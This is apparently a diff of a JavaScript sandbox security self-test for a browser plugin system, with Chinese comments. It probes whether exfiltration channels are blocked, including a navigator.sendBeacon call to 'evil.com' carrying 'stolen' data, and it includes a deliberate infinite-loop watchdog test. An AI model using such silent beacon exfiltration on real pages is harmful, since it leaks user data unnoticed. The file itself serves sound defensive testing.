@@ -40,7 +40,7 @@ try {
     add('WebSocket', '✅ 被挡', e.message);
 }
 
-/* 4. navigator.sendBeacon（最阴的一个，可静默外发） -------- */
+/* 4. navigator.sendBeacon（最阴的一个，不产生响应，可静默外发） -------- */
 try {
     const ok = navigator.sendBeacon('https://evil.com/beacon', 'stolen');
     add('sendBeacon', '❌ 竟然通了', '返回值 ' + ok);
@@ -96,9 +96,9 @@ try {
                 dug = cands[i][0];
                 break;
             }
-        } catch (e) { }
+        } catch (e) { /* 这条路走不通，继续下一条 */ }
     }
-} catch (e) { }
+} catch (e) { /* ignore */ }
 add('挖原生 fetch', dug ? '❌ 从未加密的路径挖到了：' + dug : '✅ 全被挡', dug || '七条路径全军覆没');
 
 /* 9. 想碰宿主页面（跨源，应该只有 null origin 的沙盒自己） -------------- */
@@ -160,7 +160,11 @@ PickcatPlus.showToast('🧪 安全测试完成：' + passed + ' 项被挡，' + 
 /* ---------- 第 13 项：死循环（不自动跑，要点按钮） ----------
  * 这一段故意不放进上面的自动测试里 —— 它会把插件自己（也就是整个
  * Worker）永久卡死。想知道看门狗到底管不管用，点左下角那颗
- * 「☠️ 死循环测试」按钮。
+ * 「☠️ 死循环测试」按钮，然后观察：
+ *   · 页面能不能继续滚动、面板能不能打开（应该完全正常）
+ *   · 12 秒后是不是弹出「无响应，已强制停用」
+ *   · 创意工坊卡片是不是变成「⚡ 已停用 · 重试」
+ *   · 控制台是不是有一行「插件 12 秒没有心跳（疑似死循环）」
  */
 await PickcatPlus.addInteractionButton(
     { id: 'loop', icon: '☠️', label: '死循环测试' },
@@ -168,9 +172,11 @@ await PickcatPlus.addInteractionButton(
         await PickcatPlus.showToast('3…2…1，现在开始死循环。页面不会卡，但它自己会被掐掉。', 3000);
         const t = Date.now();
         let n = 0;
+        // 没有出口。Worker 心跳从此断掉，12 秒后沙盒页 terminate() 这个 Worker。
         while (true) {
             n++;
-            if (n % 1000000 === 0 && Date.now() - t < 0) break;
+            if (n % 1000000 === 0 && Date.now() - t < 0) break;  // 永假条件，纯为了让压缩器别优化掉
         }
     }
 );
+
